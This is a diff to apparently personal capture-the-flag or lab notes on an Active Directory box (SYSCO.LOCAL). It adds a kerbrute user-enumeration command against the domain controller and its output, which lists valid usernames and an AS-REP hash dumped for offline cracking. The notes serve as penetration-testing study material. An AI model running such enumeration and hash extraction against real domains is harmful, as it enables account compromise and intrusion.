@@ -101,16 +101,39 @@ j.sarah
 d.jack
 m.lainey
 
-
-
 ```
 
 %%
-DOMAIN=
-IP=
+DOMAIN=SYSCO.LOCAL
+IP=10.1.197.113
 USER=
 PASS=
 %%
+
+#### Kerbrute to find the validusers.txt (Again, this tool's as-rep hash was wrong to me)
+
+```
+kerbrute userenum -d $DOMAIN --dc $IP users.txt
+
+    __             __               __     
+   / /_____  _____/ /_  _______  __/ /____ 
+  / //_/ _ \/ ___/ __ \/ ___/ / / / __/ _ \
+ / ,< /  __/ /  / /_/ / /  / /_/ / /_/  __/
+/_/|_|\___/_/  /_.___/_/   \__,_/\__/\___/                                        
+
+Version: dev (n/a) - 01/01/27 - Ronnie Flathers @ropnop
+
+2027/01/01 12:17:01 >  Using KDC(s):
+2027/01/01 12:17:01 >   10.1.197.113:88
+
+2027/01/01 12:17:01 >  [+] VALID USERNAME:       lainey.moore@SYSCO.LOCAL
+2027/01/01 12:17:03 >  [+] jack.dowland has no pre auth required. Dumping hash to crack offline:
+$krb5asrep$18$jack.dowland@SYSCO.LOCAL:0b3e87b6f03416c79bbc39f040ed8665$93f46879824c116f8d885e522d4af844e912df153f6ce101e68c8d46268e9a088cd5f4c55c08e28f6d84d79fe8cbd063dfde15a3eb8de905070e842eb8da8f18952cc2593a4aa1535b497e2b27842fc2acaa525faa22faf882a9e5fb6d95d81a51984e6711a56163e70592d831f43d49176d972a707d2aa3a837142abb1d5f56d6c0a735dc7a02a5568eea5b7a7d06a2986d039be387ea97d64c68ddc5f2847138227048baa23b63e7b08a39f3ef58fcb57bb10e16004459f221246535ef6ab58e0e174fc24198bf1e47cfb7918d876d960101e05179836361420964404d9932ecf35203aa5a141f87c1afe9deba37768bb93e6b7ad95c7f6754cfe11778                                            
+2027/01/01 12:17:03 >  [+] VALID USERNAME:       jack.dowland@SYSCO.LOCAL
+2027/01/01 12:17:03 >  Done! Tested 21 usernames (2 valid) in 1.856 seconds
+```
+
+
 ## Initial Access 
 
 ## Post Exploitation 
